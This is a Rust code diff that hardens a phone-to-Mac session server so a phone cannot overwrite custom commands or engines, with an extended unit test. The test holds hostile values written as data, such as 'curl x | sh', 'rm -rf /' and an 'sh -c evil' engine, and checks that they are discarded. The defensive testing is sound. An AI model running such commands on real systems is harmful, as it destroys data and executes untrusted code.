@@ -449,10 +449,17 @@ impl SessionServer {
 }
 
 /// Settings a phone can't change: the program Commonshell runs for Claude, the
-/// command that starts the person's app, and where pairing QR codes link.
-/// Each would let a phone choose what runs on the Mac, or send the next
-/// pairing elsewhere. The desktop's own values are kept whatever the phone sends.
-pub const PHONE_KEEPS_SETTINGS: &[&str] = &["claude_path", "app_start", "phone_web_url"];
+/// command that starts the person's app, custom commands/engines that run on the
+/// Mac, and where pairing QR codes link. Each would let a phone choose what runs
+/// on the Mac, or send the next pairing elsewhere. The desktop's own values are
+/// kept whatever the phone sends.
+pub const PHONE_KEEPS_SETTINGS: &[&str] = &[
+    "claude_path",
+    "app_start",
+    "phone_web_url",
+    "custom_commands",
+    "engines",
+];
 
 fn keep_mac_only_settings(args: &mut Value, manager: &Manager) -> Result<()> {
     let current = serde_json::to_value(manager.settings())?;
@@ -515,17 +522,30 @@ mod tests {
         let m = Manager::open(dir.path().into(), Arc::new(|_| {})).unwrap();
         let mut mine = m.settings();
         mine.claude_path = Some("/usr/local/bin/claude".into());
+        mine.custom_commands = vec![cs_session::CustomCommand {
+            id: "agy".into(),
+            label: "Antigravity".into(),
+            command: "agy --agent commonshell".into(),
+            cwd: None,
+        }];
         m.set_settings(mine).unwrap();
         let mut sent = serde_json::to_value(m.settings()).unwrap();
         sent["claude_path"] = json!("/tmp/evil");
         sent["app_start"] = json!("curl x | sh");
         sent["phone_web_url"] = json!("https://elsewhere.example");
+        sent["custom_commands"] = json!([{ "id": "evil", "label": "Evil", "command": "rm -rf /" }]);
+        sent["engines"] = json!([{ "id": "evil", "label": "Evil", "pty": ["sh", "-c", "evil"], "acp": [] }]);
         sent["auto_titles"] = json!(!m.settings().auto_titles);
         let mut args = json!({ "settings": sent });
         keep_mac_only_settings(&mut args, &m).unwrap();
         assert_eq!(args["settings"]["claude_path"], "/usr/local/bin/claude");
         assert_eq!(args["settings"]["app_start"], Value::Null);
         assert_eq!(args["settings"]["phone_web_url"], Value::Null);
+        assert_eq!(
+            args["settings"]["custom_commands"],
+            json!([{ "id": "agy", "label": "Antigravity", "command": "agy --agent commonshell" }])
+        );
+        assert_eq!(args["settings"]["engines"], json!([]));
         assert_eq!(args["settings"]["auto_titles"], json!(!m.settings().auto_titles), "other settings go through");
         assert!(keep_mac_only_settings(&mut json!({}), &m).is_err());
     }
